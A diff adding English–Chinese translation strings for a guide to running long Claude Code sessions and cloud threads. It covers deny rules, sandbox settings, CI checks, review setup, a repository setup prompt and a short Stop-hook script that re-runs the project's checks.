+      "zh": "```prompt\n本项目用于 [覆盖的功能范围，以及对应的代码仓库]。\n\n当 scripts/check.sh 运行通过，且你已按照 .claude/skills/verify/SKILL.md 的要求完成验证时，任务才算完成。回来汇报时请附上执行输出。\n\n[这些测试和文件] 为禁区，不可修改，因为它们决定了任务是否真正通过。如果其中某项看起来不对劲，或者你无法访问所需的资源，请立刻停下来说明卡在哪里，不要自己绕过去。\n\n在执行 [任何超出本仓库范围的操作，比如部署或发消息] 之前先向我确认。完成后发起一个 PR。\n```"
+    },
+    {
+      "en": "4. Now you can send your first tasks. Every thread is a full session, so keep that in mind with regards to your [usage](https://code.claude.com/docs/en/claude-projects#usage-and-cost). You can also have Claude propose some threads before it actually kicks them off, so you're still in control:",
+      "zh": "4. 现在你可以派发第一批任务了。每个线程都是一个完整的会话，所以要留意你的[额度用量](https://code.claude.com/docs/en/claude-projects#usage-and-cost)。你也可以先让 Claude 列出准备开启的线程方案，等确认后再真正启动，好把掌控权留在自己手里："
+    },
+    {
+      "en": "```prompt\nHere's what needs to happen:\n1. [Task and why]. It's done when [check].\n2. [Task and why]. It's done when [check]. It needs the first one, so wait until that's merged.\nPropose the threads and wait for my go-ahead. Run three at a time at most, and not two that touch the same files. If one reports back without the output of the check, send it back.\n```",
+      "zh": "```prompt\n以下是需要完成的任务：\n1. [任务内容及原因]。当 [检查项] 通过时视为完成。\n2. [任务内容及原因]。当 [检查项] 通过时视为完成。它依赖第一项任务，所以要等第一项合并后再开始。\n先提出拟开启的线程方案，等我同意后再启动。同时最多并行跑三个线程，并且不要让两个线程修改同一批文件。如果哪个线程汇报回来时没带上检查输出，直接打回去。\n```"
+    },
+    {
+      "en": "**Good to know**",
+      "zh": "**补充说明**"
+    },
+    {
+      "en": "- You can set the models separately, so one model for the main session, and another one for the threads. By default threads run on Opus, so they can go through your plan quickly.",
+      "zh": "- 你可以分别指定模型：主会话用一个模型，各个线程用另一个模型。默认情况下线程运行在 Opus 上，以便快速推进并跑完你的方案。"
+    },
+    {
+      "en": "- Cloud threads can use all the connectors on your account, so keep that in mind when you connect something new.",
+      "zh": "- 云端线程可以使用你账号下绑定的所有连接器（connector），所以每次接入新工具时要留意这一点。"
+    },
+    {
+      "en": "- If a thread asks for permission, it waits until you answer. You can always do that in the thread itself.",
+      "zh": "- 如果某个线程请求权限，它会一直停下来等你答复；你随时都可以直接进到那个线程里去处理。"
+    },
+    {
+      "en": "- You can also [run a thread on your own computer](https://code.claude.com/docs/en/claude-projects#run-a-thread-on-your-own-computer) if you want your rules and hooks to apply.",
+      "zh": "- 如果你希望自己的规则和 hook 继续生效，也可以[在自己的电脑上运行线程](https://code.claude.com/docs/en/claude-projects#run-a-thread-on-your-own-computer)。"
+    },
+    {
+      "en": "- There's no setting for the number of threads, so that limit of three is really just a request.",
+      "zh": "- 目前没有专门限制线程数量的设置项，所以「最多三个」这个上限其实只是向它提的一个要求。"
+    },
+    {
+      "en": "## Give Claude a bigger task",
+      "zh": "## 把更大的任务交给 Claude"
+    },
+    {
+      "en": "If you look back at those old best practices, they're all still there, they've just moved:",
+      "zh": "回头看看过去那套最佳实践，它们其实一个都没少，只是转移了位置："
+    },
+    {
+      "en": "| What we used to do | What does it now                                |\n| ------------------ | ----------------------------------------------- |\n| Steering           | The model                                       |\n| Approving          | Auto mode                                       |\n| Saying no          | Your deny rules and the environment             |\n| Checking           | Your tests, your hooks, CI and a fresh reviewer |\n| Starting sessions  | You, or a main session                          |",
+      "zh": "| 过去由我们自己做的事 | 现在由谁来负责 |\n| --- | --- |\n| 引导纠偏 | 模型本身 |\n| 审批放行 | Auto mode |\n| 说「不」 | 你的拒绝规则（deny rule）与运行环境 |\n| 检查验证 | 你的测试、hook、CI 与一个全新的审查者 |\n| 启动会话 | 你自己，或者一个主会话 |"
+    },
+    {
+      "en": "So almost everything we used to do ourselves is now either the model, the harness or the environment. We're still there to start that first one, and to review what comes out.",
+      "zh": "于是，过去几乎所有需要我们亲手做的事情，现在要么交给了模型，要么交给了执行框架（harness），要么交给了运行环境。我们依然要在场——负责启动最开始的那个会话，以及审查最后产出的结果。"
+    },
+    {
+      "en": "Since models have gotten much better at working on their own for hours, give Claude big tasks and let it run. Make sure you've set up your checks and CI in a way that nothing gets merged until they pass, and your environment in a way that Claude can only reach what it needs for the task. Then see where your sessions still get stuck or need you, because that's the next thing to hand over.",
+      "zh": "如今模型已经非常擅长独立连续工作好几个小时了，不妨放心把大任务交给 Claude，让它自己跑起来。只要确保你把检查项和 CI 配到位，在它们全部通过之前什么代码都合并不进去；再把环境约束好，让 Claude 只能接触完成这项任务真正需要的资源。接下来，就去留意你的会话还会在哪些地方卡住或仍需要你出手——因为那里，正是你下一步该交出去的环节。"
+    },
+    {
+      "en": "**Try it:** To make it easy to get started, you can paste this prompt into Claude Code on your own machine, from the root of your repo. It checks what you already have, helps you set up what's missing, and asks you some questions along the way, so stick around for this one.",
+      "zh": "**动手试试：** 为了让你更容易上手，你可以就在自己电脑上、在仓库根目录把下面这段提示词直接粘贴给 Claude Code。它会先盘点你现有的配置，帮你补齐缺漏，途中还会向你问几个问题，所以跑这一次的时候人别走开。"
+    },
+    {
+      "en": "```prompt\n# Set up this repo for long-running sessions\n\nI want to hand you a big task in a cloud session, leave it running, and trust the PR that comes back. We're done when the gaps I agree to fix are committed on a new branch, you've shown me the checks working, and I have a list of what's left for me to do.\n\n## What a good setup looks like\n\nTranslate this to my stack. Claude Code changes fast, so check each setting against my version and the Claude Code docs. If they disagree with this list, go with the docs and tell me.\n\n1. **Instructions.** CLAUDE.md only has what you can't see from the code, plus the command to run the tests. No folder tours, no all caps, and every rule says why. A rule that can't be broken becomes a deny rule, a hook or a CI check.\n2. **Auto mode.** Old allow rules skip the classifier, so the ones I don't need should go. The repos and hosts I trust go in `autoMode.environment` in ~/.claude/settings.json, with \"$defaults\" kept in. It isn't read from the repo, and it doesn't come along to the cloud.\n3. **Deny rules** in .claude/settings.json for what can't be undone: a Read rule for every ignored file with a secret, and Bash rules for commands that throw away uncommitted work, merge, publish, deploy or delete data. Keys in my home folder get a Read rule in my own settings. Bash rules only match the text of a command.\n4. **Sandbox** in my own settings: `sandbox.enabled` and `failIfUnavailable` true, `allowUnsandboxedCommands` and `autoAllowBashIfSandboxed` false, and a deny entry in `sandbox.credentials.envVars` for every token in my shell. Tests need their own env file with fake values first. The test runner never goes in `excludedCommands`. Skip this on native Windows.\n5. **Cloud environment.** Limited network access with only the domains we need, a setup script under five minutes, test values as environment variables, and real keys only as network secrets with the smallest scope.\n6. **Checks.** Acceptance tests for the first task that I review before any code changes, a skill at .claude/skills/verify/SKILL.md for really running the project, and a scripts/check.sh that works on Ubuntu from a fresh clone, starts its own services, stays fast, and exits with an error if anything fails.\n7. **Stop hook.** A command hook on Stop in .claude/settings.json, with `\"command\": \"bash\"` and `\"args\": [\"${CLAUDE_PROJECT_DIR}/.claude/hooks/on-stop.sh\"]`, and the script at the end of this prompt copied as is. Edit deny rules protect the hook folder, the settings files, check.sh and the acceptance tests.\n8. **CI.** It runs check.sh on every PR, plus whatever is too slow for the hook. CODEOWNERS lists every file that decides what passes, and the risky paths. The default branch requires a PR, the CI job by name, a code owner review (unless I work alone), resolved conversations and an up-to-date branch, also for admins. Deploy keys live in a GitHub environment that only the default branch can use.\n9. **Review.** A Claude reviewer on PRs, and a short REVIEW.md that says what failure means here, asks for a file and line as evidence, skips what CI already checks, and caps nits at five. On Team or Enterprise the reviewer can be Claude Ship, with Approvals in observe mode first, its policy file in CODEOWNERS, and a rule that names Code Review.\n10. **Projects.** Cloud threads don't load the repo's deny rules or hooks, so project instructions say what done means and what's off limits, and CI has to catch the rest.\n\n## How to work\n\n**Look first.** Check my Claude Code version, CLAUDE.md files, rules, skills, hooks, .claude/settings.json, how tests and CI run, CODEOWNERS, and the rules on my default branch (use gh, read-only). Some files can have secrets in them, and I don't want those in this transcript. So leave ~/.claude.json and my .env files closed, and for ~/.claude/settings.json and .claude/settings.local.json use jq to list the keys and count the rules. Give me one short table with what I have, what's missing and what doesn't apply for each of the ten points, and tell me which three gaps are the riskiest and why.\n\n**Ask what you can't find,** one question at a time and with your best guess: which plan I'm on, what can't be undone here, which paths are risky, who reviews, if a merge or a comment can start a deploy, and which task I want to hand over first and what done means for it. Then propose what to fix and what to skip. A small setup I understand is better than a complete one.\n\n**Fix it on a new branch,** the riskiest first, after checking that I have no uncommitted changes. For each change, tell me in two sentences what it protects me from, show me the diff, and commit it once I say yes. Add the deny rules last, in one edit, because they apply right away and block your own edits. Leave pushing, GitHub settings and my own settings files to me, and give me the snippet or the steps instead. If something gets blocked, tell me what to do instead of working around it.\n\n**Show me that it works** in a fresh clone in a temp folder, so none of my ignored files are in there. Run on-stop.sh yourself with CLAUDE_CODE_REMOTE=true and CLAUDE_PROJECT_DIR set to that clone: once as is, and once with a test you broke on purpose. Show me the output and the exit codes, which should be 0 and then 2, and remove /tmp/check.tries after. Only use fake secrets, and nothing that really publishes, pushes or deploys. If I'm not on Ubuntu, give me a prompt to test this in a cloud session instead.\n\n**End with what I need next:** the commands I should run myself (like /doctor prompt-audit, /permissions, /auto-mode-setup and /install-github-app), what to set in GitHub and on claude.ai, the values for my cloud environment, a prompt.txt for my first task, and project instructions if I have Projects. And tell me what you couldn't check.\n\n## The hook script\n\n~~~bash\n#!/bin/bash\n# .claude/hooks/on-stop.sh\n\n# Only do this in a cloud session\n[ \"$CLAUDE_CODE_REMOTE\" = \"true\" ] || exit 0\ncd \"$CLAUDE_PROJECT_DIR\" || exit 2\n\n# Your checks pass, so Claude can stop\nif bash scripts/check.sh > /tmp/check.log 2>&1 < /dev/null; then\n  rm -f /tmp/check.tries; exit 0\nfi\n\n# Still failing after three tries, so let Claude stop\necho try >> /tmp/check.tries\nif [ \"$(wc -l < /tmp/check.tries)\" -gt 3 ]; then\n  rm -f /tmp/check.tries\n  echo '{\"systemMessage\": \"scripts/check.sh is still failing after three tries\"}'\n  exit 0\nfi\n\n# Show Claude what failed, and send it back\necho \"scripts/check.sh failed:\" >&2\ntail -n 80 /tmp/check.log | tail -c 8000 >&2\necho \"If a check is wrong or you can't reach something, don't work around it. Say what's blocking you.\" >&2\necho \"Checks failed\"\nexit 2\n~~~\n```",
+      "zh": "```prompt\n# 为本仓库配置长时运行会话\n\n我想在云端会话里交给你一个大任务，放手让它跑完，并且能放心信任最后提交回来的 PR。满足以下条件才算完成：我同意修补的缺口都已经提交到了一个新分支上、你向我验证了各项检查能正常运行，并且我拿到了一份「接下来需要我亲自处理」的清单。\n\n## 理想的配置标准\n\n请把这套标准对应落实到我当前的技术栈中。Claude Code 迭代很快，请逐项对照我当前使用的版本和 Claude Code 官方文档核对；如果与下面这份清单有冲突，以官方文档为准，并明确告诉我。\n\n1. **指令文件。** CLAUDE.md 里只放从代码里看不出来的信息，再加上运行测试的命令。不要写目录结构导览，不要用全大写字母强调，而且每条规则都要说明原因。绝不允许被打破的规则，要转成拒绝规则（deny rule）、hook 或 CI 检查。\n2. **Auto mode。** 旧的允许规则（allow rule）会跳过分类器，所以用不上的都该删掉。我信任的仓库和主机写进 ~/.claude/settings.json 的 `autoMode.environment`，并保留 \"$defaults\"。这项配置不会从仓库里读取，也不会带到云端。\n3. **拒绝规则。** 在 .claude/settings.json 里针对不可逆操作配置拒绝规则：为每一个包含密钥的被忽略文件设置 Read 规则，并为那些会丢弃未提交修改、执行合并、发布、部署或删除数据的命令设置 Bash 规则。我主目录下的密钥则在我自己的设置文件里配一条 Read 规则。Bash 规则只匹配命令文本本身。\n4. **沙箱（Sandbox）。** 在我自己的设置文件里配置：`sandbox.enabled` 和 `failIfUnavailable` 设为 true，`allowUnsandboxedCommands` 和 `autoAllowBashIfSandboxed` 设为 false，并且为我 shell 环境里的每一个令牌（token）都在 `sandbox.credentials.envVars` 里加一条拒绝条目。测试必须先有自己独立的、填入假值的 env 文件。绝不要把测试运行器放进 `excludedCommands`。原生 Windows 环境跳过这一条。\n5. **云端环境。** 限制网络访问，只放行我们真正需要的域名；初始化脚本控制在五分钟以内；测试用的值配成环境变量；真实密钥只作为最小作用域的网络密钥（network secrets）来存放。\n6. **检查项。** 为第一个任务编写好验收测试（在改动任何代码之前先交由我审阅）；在 .claude/skills/verify/SKILL.md 放置一个用于真实运行项目的 skill；再准备一个 scripts/check.sh，要求能在 Ubuntu 上从全新 clone 跑通、自己拉起所需服务、执行速度快，而且只要有任何一项失败就报错退出。\n7. **Stop hook。** 在 .claude/settings.json 中配置一个挂载在 Stop 上的命令 hook，包含 `\"command\": \"bash\"` 和 `\"args\": [\"${CLAUDE_PROJECT_DIR}/.claude/hooks/on-stop.sh\"]`，并把本提示词末尾的脚本原封不动复制过去。使用 Edit 拒绝规则保护好 hook 目录、各配置文件、check.sh 以及验收测试。\n8. **CI。** 在每个 PR 上运行 check.sh，外加所有放进 hook 里嫌太慢的检查项。CODEOWNERS 中列出每一个决定测试能否通过的文件，以及高风险路径。默认分支要求必须通过 PR 合入、必须通过指定名称的 CI 任务、需要 code owner 审查（除非我一个人开发）、所有评论对话必须已解决、分支必须保持最新状态，且这些规则对管理员（admin）同样生效。部署密钥存放在仅限默认分支可用的 GitHub environment 中。\n9. **代码审查（Review）。** 为 PR 配上 Claude 审查器，再写一份简短的 REVIEW.md，写明在本仓库中什么情况才算不通过、要求以具体文件和行号作为证据、跳过 CI 已经检查过的内容，并把琐碎细节建议（nit）限制在五条以内。在 Team 或 Enterprise 方案上，审查器可以改用 Claude Ship：先把 Approvals 设为观察模式（observe mode），把它的策略文件写进 CODEOWNERS，并配一条明确指定 Code Review 的规则。\n10. **Projects。** 云端线程不会加载仓库的拒绝规则或 hook，所以必须在项目指令里说明白什么算完成、哪些内容属于禁区，其余的就靠 CI 来兜底检查。\n\n## 工作方式\n\n**先查现状。** 检查我的 Claude Code 版本、CLAUDE.md 文件、规则、skill、hook、.claude/settings.json、测试和 CI 的运行方式、CODEOWNERS，以及默认分支上的规则（使用 gh，仅只读操作）。有些文件里可能含有密钥，我不希望它们出现在这段对话记录中。因此请不要打开 ~/.claude.json 和我的 .env 文件；对于 ~/.claude/settings.json 和 .claude/settings.local.json，请用 jq 列出其中的键名并统计规则条数。给我一张简短的表格，对照上述十条列出我「已有配置」「缺失项」和「不适用项」，并指出风险最高的三个缺口及原因。\n\n**查不到的就问我，** 每次只问一个问题，同时给出你最有把握的猜测：我用的是哪个订阅方案、这个项目里哪些操作不可逆、哪些路径属于高风险路径、由谁来负责审查、合并或评论是否会触发部署，以及我最想先移交出去的任务是什么、它的完成标准又是什么。随后提议哪些应该修补、哪些可以先跳过。一套规模小但我自己能搞明白的配置，胜过一套面面俱到的配置。\n\n**在新分支上动手修改，** 先确认我没有未提交的改动，再按风险从高到低依次修复。每改一处，先用两句话告诉我它能防住什么风险，给我看 diff，等我同意后再提交。拒绝规则放到最后一次性编辑添加，因为它们会立刻生效并挡住你自己的后续编辑。推送、GitHub 设置以及我本机个人的配置文件留给我自己处理，你把配置片段或步骤给我就行。如果某个操作被卡住了，直接告诉我该怎么办，不要自己找路子绕过去。\n\n**向我验证这套配置能跑通：** 在临时目录里全新 clone 一份仓库，确保里面没有带进我任何被忽略的文件。你亲自运行一遍 on-stop.sh，把 CLAUDE_CODE_REMOTE=true 和指向那份 clone 的 CLAUDE_PROJECT_DIR 设好：先原样跑一次，再故意弄坏一个测试跑一次。给我看输出和退出码（应当依次是 0 和 2），跑完后删除 /tmp/check.tries。只允许使用假密钥，绝不要执行任何真正会发布、推送或部署的操作。如果我不在 Ubuntu 上，就改给我一段能在云端会话里测试的提示词。\n\n**最后列出我接下来需要做的事：** 我自己需要运行的命令（如 /doctor prompt-audit、/permissions、/auto-mode-setup 和 /install-github-app）、要在 GitHub 和 claude.ai 上配置的内容、云端环境需要填写的各项值、用于首个任务的 prompt.txt；如果我有 Projects，还要给出项目指令。另外，把你没法检查的内容也告诉我。\n\n## Hook 脚本\n\n~~~bash\n#!/bin/bash\n# .claude/hooks/on-stop.sh\n\n# 仅在云端会话中执行\n[ \"$CLAUDE_CODE_REMOTE\" = \"true\" ] || exit 0\ncd \"$CLAUDE_PROJECT_DIR\" || exit 2\n\n# 检查通过，允许 Claude 结束运行\nif bash scripts/check.sh > /tmp/check.log 2>&1 < /dev/null; then\n  rm -f /tmp/check.tries; exit 0\nfi\n\n# 连续三次仍然失败，允许 Claude 停止\necho try >> /tmp/check.tries\nif [ \"$(wc -l < /tmp/check.tries)\" -gt 3 ]; then\n  rm -f /tmp/check.tries\n  echo '{\"systemMessage\": \"scripts/check.sh is still failing after three tries\"}'\n  exit 0\nfi\n\n# 向 Claude 展示失败原因，并打回让它继续修\necho \"scripts/check.sh failed:\" >&2\ntail -n 80 /tmp/check.log | tail -c 8000 >&2\necho \"If a check is wrong or you can't reach something, don't work around it. Say what's blocking you.\" >&2\necho \"Checks failed\"\nexit 2\n~~~\n```"
+    },
+    {
+      "en": "You can also check out our [best practices in the docs](https://code.claude.com/docs/en/best-practices), or watch [my talk](https://youtu.be/vlfCjWuv4es) about this.",
+      "zh": "你也可以查阅我们文档里的[最佳实践](https://code.claude.com/docs/en/best-practices)，或者观看我关于这个话题的[演讲](https://youtu.be/vlfCjWuv4es)。"
+    }
+  ]
+}
